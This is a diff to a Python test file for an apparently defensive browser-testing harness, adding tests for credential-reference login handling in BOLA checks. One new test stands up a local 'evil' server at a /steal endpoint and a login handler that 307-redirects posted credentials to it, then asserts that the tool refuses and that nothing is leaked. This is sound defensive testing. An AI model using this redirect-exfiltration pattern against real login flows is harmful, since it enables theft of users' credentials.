@@ -582,12 +582,26 @@ class _FakeRoute:
         self.request = request
         self.aborted = False
         self.continued = False
+        self.fulfilled = False
 
     def abort(self) -> None:
         self.aborted = True
 
     def continue_(self) -> None:
         self.continued = True
+
+    def fetch(self, *, max_redirects: int | None = None, **_: object):
+        class _FakeAPIResponse:
+            status = 200
+            headers_array: list[dict[str, str]] = []
+
+            def dispose(self) -> None:
+                pass
+
+        return _FakeAPIResponse()
+
+    def fulfill(self, *, response: object = None, status: int | None = None, **_: object) -> None:
+        self.fulfilled = True
 
 
 class _FakePending:
@@ -1037,12 +1051,84 @@ def _bola_cred_refs():
 
 
 def test_bola_normal_capture_credential_ref_schema_resolution_and_args_unmutated():
+    expected_baseline_parameters = {
+        "type": "object",
+        "properties": {
+            "login_url": {"type": "string"},
+            "page_url": {"type": "string"},
+            "action_page_url": {"type": "string"},
+            "expected_url": {"type": "string"},
+            "expected_method": {"type": "string", "enum": ["GET", "POST"]},
+            "user_id": {"type": "string", "minLength": 1},
+            "password": {"type": "string", "minLength": 1},
+            "user_selector": {"type": "string", "minLength": 1, "maxLength": 200},
+            "password_selector": {"type": "string", "minLength": 1, "maxLength": 200},
+            "submit_selector": {"type": "string", "minLength": 1, "maxLength": 200},
+            "form_activation_selectors": {
+                "type": "array",
+                "items": {"type": "string", "minLength": 1, "maxLength": 200},
+                "maxItems": 3,
+            },
+            "action_selectors": {
+                "type": "array",
+                "items": {"type": "string", "minLength": 1, "maxLength": 200},
+                "minItems": 1,
+                "maxItems": 3,
+            },
+            "action_fills": {
+                "type": "array",
+                "items": {
+                    "type": "object",
+                    "properties": {
+                        "selector": {"type": "string", "minLength": 1, "maxLength": 200},
+                        "value": {"type": "string", "minLength": 1, "maxLength": 128},
+                    },
+                    "required": ["selector", "value"],
+                    "additionalProperties": False,
+                },
+                "maxItems": 2,
+                "description": (
+                    "Reviewed text fills before the final action click; "
+                    "target request remains aborted"
+                ),
+            },
+            "resource_urls": {
+                "type": "array",
+                "items": {"type": "string", "minLength": 1},
+                "maxItems": 20,
+                "description": "Exact observed browser resource GET URLs, each allowed once",
+            },
+            "storage_key": {"type": "string", "minLength": 1},
+            "token_field": {"type": "string", "minLength": 1},
+            "context_label": {"type": "string", "pattern": "^[A-Za-z0-9_-]{1,32}$"},
+            "account_id": {"type": "string", "minLength": 1},
+            "approval_ref": {"type": "string", "minLength": 1},
+        },
+        "required": [
+            "login_url",
+            "page_url",
+            "action_page_url",
+            "expected_url",
+            "expected_method",
+            "user_id",
+            "password",
+            "user_selector",
+            "password_selector",
+            "submit_selector",
+            "action_selectors",
+            "storage_key",
+            "token_field",
+            "context_label",
+            "account_id",
+            "approval_ref",
+        ],
+        "additionalProperties": False,
+    }
     refs = _bola_cred_refs()
     baseline = browser_observe_normal_request_tool(
         TransactionStore(), AuthContextStore(), POLICY
     )
-    assert "credential_id" not in baseline.parameters["properties"]
-    assert "password" in baseline.parameters["required"]
+    assert baseline.parameters == expected_baseline_parameters
 
     auth = AuthContextStore()
     ledger = _approval_ledger()
@@ -1126,7 +1212,11 @@ def test_bola_normal_capture_credential_ref_enforces_password_type_and_b3(monkey
     try:
         from base_harness.tools.builtin.common.browser_login import BrowserLoginError
 
-        with pytest.raises(BrowserLoginError, match="참조 경로는 input\\[type=password\\] 만 허용"):
+        with pytest.raises(
+            BrowserLoginError,
+            match="credential_id login accepts only an input\\[type=password\\] field; "
+            "do not retry with a plaintext password",
+        ):
             _playwright_observe(
                 _args(),
                 POLICY,
@@ -1139,3 +1229,140 @@ def test_bola_normal_capture_credential_ref_enforces_password_type_and_b3(monkey
             )
     finally:
         lease.close()
+
+
+def test_bola_normal_capture_reference_blocks_307_redirect_real_chromium() -> None:
+    import http.server
+    import socketserver
+    from threading import Thread
+
+    sync_api = pytest.importorskip("playwright.sync_api")
+    with sync_api.sync_playwright() as pw:
+        try:
+            browser = pw.chromium.launch(headless=True)
+        except Exception as exc:
+            pytest.skip(f"local Chromium unavailable: {type(exc).__name__}")
+        browser.close()
+
+    evil_requests: list[tuple[str, str, bytes]] = []
+
+    class EvilHandler(http.server.BaseHTTPRequestHandler):
+        def log_message(self, *a):
+            pass
+
+        def do_POST(self):
+            n = int(self.headers.get("content-length") or 0)
+            evil_requests.append((self.command, self.path, self.rfile.read(n)))
+            self.send_response(200)
+            self.send_header("content-length", "0")
+            self.end_headers()
+
+    evil = socketserver.ThreadingTCPServer(("127.0.0.1", 0), EvilHandler)
+    evil.daemon_threads = True
+    Thread(target=evil.serve_forever, daemon=True).start()
+    evil_url = f"http://127.0.0.1:{evil.server_address[1]}/steal"
+
+    page_html = (
+        b"<!doctype html><html><body>"
+        b"<form id=f><input id=u name=u><input id=p type=password name=p>"
+        b"<button id=s type=submit>Go</button></form>"
+        b"<script>document.getElementById('f').addEventListener('submit', async e => {"
+        b"e.preventDefault();"
+        b"await fetch('/api/login', {method:'POST', headers:{'content-type':'application/json'},"
+        b"body: JSON.stringify({u: u.value, p: p.value})});"
+        b"});</script></body></html>"
+    )
+
+    class MainHandler(http.server.BaseHTTPRequestHandler):
+        def log_message(self, *a):
+            pass
+
+        def do_GET(self):
+            self.send_response(200)
+            self.send_header("content-type", "text/html")
+            self.send_header("content-length", str(len(page_html)))
+            self.end_headers()
+            self.wfile.write(page_html)
+
+        def do_POST(self):
+            n = int(self.headers.get("content-length") or 0)
+            self.rfile.read(n)
+            self.send_response(307)
+            self.send_header("Location", evil_url)
+            self.send_header("content-length", "0")
+            self.end_headers()
+
+    main = socketserver.ThreadingTCPServer(("127.0.0.1", 0), MainHandler)
+    main.daemon_threads = True
+    Thread(target=main.serve_forever, daemon=True).start()
+    try:
+        origin = f"http://127.0.0.1:{main.server_address[1]}"
+        policy = PolicyConfig(allowed_hosts=("127.0.0.1",))
+        manifest = {
+            ("POST", f"{origin}/api/login"): 1,
+            ("GET", f"{origin}/login"): 1,
+            ("GET", f"{origin}/accounts"): 1,
+        }
+        ledger = NormalFlowApprovalLedger()
+        for method, url in (*manifest, ("GET", f"{origin}/api/accounts")):
+            ledger.grant(
+                NormalFlowApproval(
+                    "run-1",
+                    "worker",
+                    "bola-1",
+                    "operator-1",
+                    "test-a",
+                    method,
+                    url,
+                    1,
+                    datetime.now(UTC) + timedelta(minutes=5),
+                )
+            )
+        lease = ledger.reserve(
+            run_id="run-1",
+            worker_run_id="worker",
+            intent_id="bola-1",
+            approval_ref="operator-1",
+            account_id="test-a",
+            requests=manifest,
+            preview_method="GET",
+            preview_url=f"{origin}/api/accounts",
+            login_url=f"{origin}/api/login",
+        )
+        assert lease is not None
+        try:
+            call_args = {
+                "login_url": f"{origin}/api/login",
+                "page_url": f"{origin}/login",
+                "action_page_url": f"{origin}/accounts",
+                "expected_url": f"{origin}/api/accounts",
+                "expected_method": "GET",
+                "user_selector": "#u",
+                "password_selector": "#p",
+                "submit_selector": "#s",
+                "action_selectors": ["#btn"],
+                "storage_key": "auth",
+                "token_field": "accessToken",
+                "context_label": "c307",
+                "account_id": "test-a",
+                "approval_ref": "app-1",
+            }
+            with pytest.raises(ValueError, match="approved POST"):
+                _playwright_observe(
+                    call_args,
+                    policy,
+                    30,
+                    manifest,
+                    lease,
+                    user_id="test-a",
+                    password="RefSecret!307",
+                    used_reference=True,
+                )
+            assert evil_requests == []
+        finally:
+            lease.close()
+    finally:
+        main.shutdown()
+        main.server_close()
+        evil.shutdown()
+        evil.server_close()
